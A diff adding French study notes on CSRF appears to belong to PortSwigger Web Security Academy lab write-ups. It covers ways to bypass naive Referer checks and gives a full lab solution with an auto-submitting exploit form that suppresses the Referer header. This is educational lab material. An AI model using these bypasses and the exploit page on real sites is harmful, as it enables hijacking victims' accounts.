@@ -111,6 +111,21 @@ document.location = 'https://vulnerable-website.com/account/transfer-payment?rec
 ```html
 <meta name="referrer" content="never">
 ```
+
+**Validation naïve contournable**
+- Si l'application vérifie que le domaine du `Referer` commence par la valeur attendue, l'attaquant l'utilise comme sous-domaine de son propre domaine :
+```
+http://vulnerable-website.com.attacker-website.com/csrf-attack
+```
+
+- Si elle vérifie seulement que le `Referer` contient son nom de domaine, l'attaquant place la valeur ailleurs dans l'URL :
+```
+http://attacker-website.com/csrf-attack?vulnerable-website.com
+```
+
+- Piège : ça marche souvent dans Burp mais plus dans le navigateur, car de nombreux navigateurs suppriment la query string du `Referer` par défaut.
+- Contournement : faire envoyer à la réponse qui contient l'exploit l'en-tête `Referrer-Policy: unsafe-url`, pour que l'URL complète, query string comprise, soit transmise. Attention à l'orthographe : ici `Referrer` prend bien deux r.
+
 ## Comment détecter
 - 
 
@@ -503,5 +518,44 @@ This lab's email change functionality is vulnerable to CSRF. It attempts to bloc
 To solve the lab, use your exploit server to host an HTML page that uses a CSRF attack to change the viewer's email address.
 
 You can log in to your own account using the following credentials: `wiener:peter`
+#### Solution
+1. Login `wiener:peter`. Capturer la requête `POST /my-account/change-email` depuis l'UI. Observer dans Burp : cookie `session` en `SameSite=None`, pas de token CSRF dans le body (seulement `email`).
 
+2. Caractériser la validation du Referer en Repeater avec le cookie wiener :
+   ```http
+   POST /my-account/change-email
+   Cookie: session=<wiener>
+   Referer: https://evil.net/foo
+
+   email=sanity@foo.net
+   ```
+   - Referer qui ne commence pas par l'origine du lab : `400 "Invalid referer header"`.
+   - Referer supprimé entièrement : `302 Location: /my-account?id=wiener`, email changé.
+   La validation ne s'applique que si le header est présent. L'absence totale est acceptée.
+
+3. Dans l'exploit, forcer le navigateur à ne pas envoyer de Referer. `<meta name="referrer" content="no-referrer">` dans le `<head>` suffit : toutes les requêtes émises par la page ne porteront aucun Referer.
+
+4. Exploit HTML à déposer sur l'exploit server (`responseBody`) :
+   ```html
+   <html>
+   <head>
+       <meta name="referrer" content="no-referrer">
+   </head>
+   <body>
+       <form action="https://<lab-id>.web-security-academy.net/my-account/change-email" method="POST">
+           <input type="hidden" name="email" value="pwned@attacker-exploit.net">
+       </form>
+       <script>document.forms[0].submit();</script>
+   </body>
+   </html>
+   ```
+
+5. Exploit server : `Store`, `View exploit` pour auto-test (email wiener change), remettre un email différent, puis `Deliver exploit to victim`. Le POST cross-site du bot admin part avec le cookie session (SameSite=None l'autorise) et sans Referer : le serveur n'a aucun motif de rejet, email admin changé, lab validé.
+
+### Lab: CSRF with broken Referer validation
+This lab's email change functionality is vulnerable to CSRF. It attempts to detect and block cross domain requests, but the detection mechanism can be bypassed.
+
+To solve the lab, use your exploit server to host an HTML page that uses a CSRF attack to change the viewer's email address.
+
+You can log in to your own account using the following credentials: `wiener:peter`
 #### Solution
